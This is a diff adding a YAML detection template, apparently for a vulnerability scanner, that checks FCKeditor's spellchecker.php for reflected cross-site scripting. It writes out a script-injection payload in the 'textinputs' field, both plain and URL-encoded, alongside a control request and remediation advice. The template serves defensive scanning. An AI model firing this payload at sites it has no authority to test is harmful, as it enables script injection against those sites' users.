@@ -1,0 +1,107 @@
+# FCKeditor — reflected XSS through the "textinputs" field of the spell checker script
+#
+# editor/dialog/fck_spellerpages/spellerpages/server-scripts/spellchecker.php of FCKeditor writes the keys of the posted
+# "textinputs" array into a JavaScript block without encoding, so a key that closes the script element and adds a new
+# one is returned as live markup.
+#
+# Detection (QoD 75, non-intrusive: the POST only carries a text field and stores nothing). For each of the web root,
+# /fckeditor and /FCKeditor:
+#   1. POST {dir}/editor/dialog/fck_spellerpages/spellerpages/server-scripts/spellchecker.php with
+#      textinputs[</script><script>alert('noctis-<random>')</script>]=zz must answer 200 with the script element
+#      verbatim.
+#   2. Control: the same POST sent to a random .php script of the same directory must NOT be reflected, so servers
+#      that echo the body of any request are discarded.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_fckeditor_textinputs_xss_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: a random token instead of a fixed marker, and the control request.
+uid: 18fd70f6-81bb-4c66-934d-6e2d6ae034a5
+name: "FCKeditor spellchecker.php textinputs reflected XSS"
+description: |
+  Detects the reflected cross-site scripting through the textinputs field of the spell checker script
+  (spellchecker.php) of FCKeditor.
+
+  For the web root, /fckeditor and /FCKeditor, the test posts a textinputs array whose key closes the script element
+  and adds a new script element carrying a random token, and reports the vulnerability when the reply is a 200
+  containing that element with its angle brackets unescaped. A control request posts the same form to a random .php
+  script of the same directory; a server that reflects it as well is only echoing the request and is not reported.
+  Nothing is stored on the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [fckeditor, xss, reflected]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis-" + rand_hex(6);
+      #{ tag: "<script>alert('" + m + "')</script>", enc: "textinputs%5B%3C%2Fscript%3E%3Cscript%3Ealert(%27" + m + "%27)%3C%2Fscript%3E%5D=zz", ctl: "/" + "noctis" + rand_hex(8) + ".php" }
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: base
+      over: ["", "/fckeditor", "/FCKeditor"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-v
+    action: set_var
+    var_name: v
+    var_value: {ok: false}
+
+  - id: inject
+    action: http_request
+    method: POST
+    path: "{{base}}/editor/dialog/fck_spellerpages/spellerpages/server-scripts/spellchecker.php"
+    port: "{{port}}"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{sc.enc}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: resp
+
+  - id: control
+    action: http_request
+    method: POST
+    path: "{{base}}/editor/dialog/fck_spellerpages/spellerpages/server-scripts{{sc.ctl}}"
+    port: "{{port}}"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{sc.enc}}"
+    condition: 'resp.status == 200 && type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: resp.status == 200 && type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0 && type_of(ctl.body) == "string" && ctl.status > 0 && stridx(ctl.body, sc.tag) < 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "FCKeditor spellchecker.php textinputs reflected XSS"
+        description: "Posting a textinputs key carrying a script element to the FCKeditor spell checker script under {{base}} returned the element with its markup unescaped (the same form posted to a random script was not reflected): the field is reflected and the page is open to cross-site scripting."
+        remediation: "Remove the spell checker (fck_spellerpages) from the FCKeditor installation or update to a release that encodes the textinputs field."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{base}}/editor/dialog/fck_spellerpages/spellerpages/server-scripts/spellchecker.php textinputs[</script><script>alert('noctis-token')</script>]=zz on port {{port}} reflected the script element unescaped; the same form on a random script was not reflected"
+      stop: true
